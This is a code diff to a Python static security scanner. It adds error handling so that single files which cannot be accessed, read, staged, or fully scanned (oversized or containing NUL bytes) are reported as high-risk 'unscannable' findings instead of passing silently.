+    finding = _unscannable_finding(rel_staged, reason, in_test=False)
+    counts = {'CRITICAL': 0, 'HIGH': 1, 'MEDIUM': 0, 'LOW': 0, 'INFO': 0}
+    permissions = {
+        'has_scripts': False,
+        'script_types': [],
+        'external_domains_count': 0,
+        'external_domains_sample': [],
+        'reads_credentials': False,
+        'modifies_persistence_or_agents': False,
+        'remote_install_or_binary': False,
+        'dynamic_code_or_shell': False,
+        'telemetry_or_fingerprinting': False,
+    }
+    return {
+        'label': label,
+        'path': str(file_path),
+        'grade': 'HIGH_RISK',
+        'max_severity': 'HIGH',
+        'files_scanned': 0,
+        'scripts_scanned': 0,
+        'skipped_test_files': 0,
+        'counts': counts,
+        'permissions': permissions,
+        'findings': [asdict(finding)],
+    }
+
+
 def _scan_single_file_target(file_path: Path, *, repo_label: str = '', include_tests: bool = True) -> dict:
     """Scan a single regular file using `scan_directory`'s exact rule set and report schema."""
-    real_file = file_path.resolve()
-    size = real_file.stat().st_size
     parent_name = file_path.parent.name
     preserve_parent = (
         bool(parent_name)
@@ -6956,37 +7904,86 @@ def _scan_single_file_target(file_path: Path, *, repo_label: str = '', include_t
     rel_staged = f'{parent_name}/{file_path.name}' if preserve_parent else file_path.name
     label = repo_label or rel_staged
 
+    try:
+        real_file = file_path.resolve()
+        size = real_file.stat().st_size
+    except OSError as exc:
+        return _build_single_file_unscannable_result(
+            label,
+            file_path,
+            rel_staged,
+            f'File could not be accessed ({type(exc).__name__}); static security review incomplete.',
+        )
+
     with tempfile.TemporaryDirectory(prefix='skillvet-file-') as tmp:
         stage_root = Path(tmp)
         staged = stage_root / rel_staged
         staged.parent.mkdir(parents=True, exist_ok=True)
-        if size <= 2 * 1024 * 1024:
-            shutil.copyfile(real_file, staged)
-        else:
-            with real_file.open('rb') as fh:
-                head = fh.read(4096)
-            with staged.open('wb') as out:
-                out.write(head)
-                pad_len = max(0, (MAX_FILE_BYTES + 1) - len(head))
-                if pad_len:
-                    out.write(b' ' * pad_len)
+        try:
+            if size <= 2 * 1024 * 1024:
+                shutil.copyfile(real_file, staged)
+            else:
+                with real_file.open('rb') as fh:
+                    head = fh.read(4096)
+                with staged.open('wb') as out:
+                    out.write(head)
+                    pad_len = max(0, (MAX_FILE_BYTES + 1) - len(head))
+                    if pad_len:
+                        out.write(b' ' * pad_len)
+        except OSError as exc:
+            return _build_single_file_unscannable_result(
+                label,
+                real_file,
+                rel_staged,
+                f'File could not be read for scanning ({type(exc).__name__}); static security review incomplete.',
+            )
+
         res = scan_directory(stage_root, repo_label=label, include_tests=include_tests)
 
         if (
             res['files_scanned'] == 0
             and not res['findings']
-            and 0 < size <= MAX_FILE_BYTES
+            and size > 0
             and file_path.suffix.lower() not in BENIGN_MEDIA_EXTS
         ):
-            raw = real_file.read_bytes()
-            if b'\x00' not in raw and not raw.startswith((b'\xff\xfe', b'\xfe\xff')):
+            if size > MAX_FILE_BYTES:
+                return _build_single_file_unscannable_result(
+                    label,
+                    real_file,
+                    rel_staged,
+                    f'File is {size} bytes, above the {MAX_FILE_BYTES}-byte scan limit; it was not reviewed.',
+                )
+            try:
+                raw = real_file.read_bytes()
+            except OSError as exc:
+                return _build_single_file_unscannable_result(
+                    label,
+                    real_file,
+                    rel_staged,
+                    f'File could not be read for scanning ({type(exc).__name__}); static security review incomplete.',
+                )
+            if b'\x00' in raw or raw.startswith((b'\xff\xfe', b'\xfe\xff')):
+                return _build_single_file_unscannable_result(
+                    label,
+                    real_file,
+                    rel_staged,
+                    UNSCANNABLE_NUL_REASON,
+                )
+            try:
                 staged.unlink()
                 fallback_rel = f'{rel_staged}.txt'
                 shutil.copyfile(real_file, stage_root / fallback_rel)
-                res = scan_directory(stage_root, repo_label=label, include_tests=include_tests)
-                for finding in res['findings']:
-                    if finding.get('file') == fallback_rel:
-                        finding['file'] = rel_staged
+            except OSError as exc:
+                return _build_single_file_unscannable_result(
+                    label,
+                    real_file,
+                    rel_staged,
+                    f'File could not be staged for fallback scanning ({type(exc).__name__}); static security review incomplete.',
+                )
+            res = scan_directory(stage_root, repo_label=label, include_tests=include_tests)
+            for finding in res['findings']:
+                if finding.get('file') == fallback_rel:
+                    finding['file'] = rel_staged
 
         res['path'] = str(real_file)
         return res
